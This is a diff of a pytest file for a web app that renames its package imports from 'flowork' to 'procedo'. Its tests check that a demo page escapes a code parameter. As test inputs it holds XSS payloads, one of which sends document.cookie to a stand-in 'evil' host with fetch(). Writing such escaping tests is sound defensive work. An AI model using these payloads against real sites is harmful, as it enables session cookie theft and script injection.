@@ -12,8 +12,8 @@ from pathlib import Path
 import pytest
 from fastapi.testclient import TestClient
 
-from flowork.api import load_definition
-from flowork.contrib.web.app import create_app
+from procedo.api import load_definition
+from procedo.contrib.web.app import create_app
 
 EXAMPLES = Path(__file__).parent.parent / "examples"
 
@@ -308,7 +308,7 @@ def test_demo_page_escapes_code_param() -> None:
     """
     import json as _json
 
-    from flowork.contrib.web.app import _demo_page
+    from procedo.contrib.web.app import _demo_page
 
     malicious = "x'});fetch('http://evil/'+document.cookie);//"
     page = _demo_page(malicious)
@@ -322,7 +322,7 @@ def test_demo_page_escapes_script_close_tag() -> None:
     json.dumps 不转义 < > &：code 传 `</script><img onerror=...>` 会提前结束
     脚本块并把后续内容当 HTML 解析。修法=JS 字面量里的 < > & 转成 \\u003c 等。
     """
-    from flowork.contrib.web.app import _demo_page
+    from procedo.contrib.web.app import _demo_page
 
     malicious = "</script><img src=x onerror=alert(1)>"
     page = _demo_page(malicious)
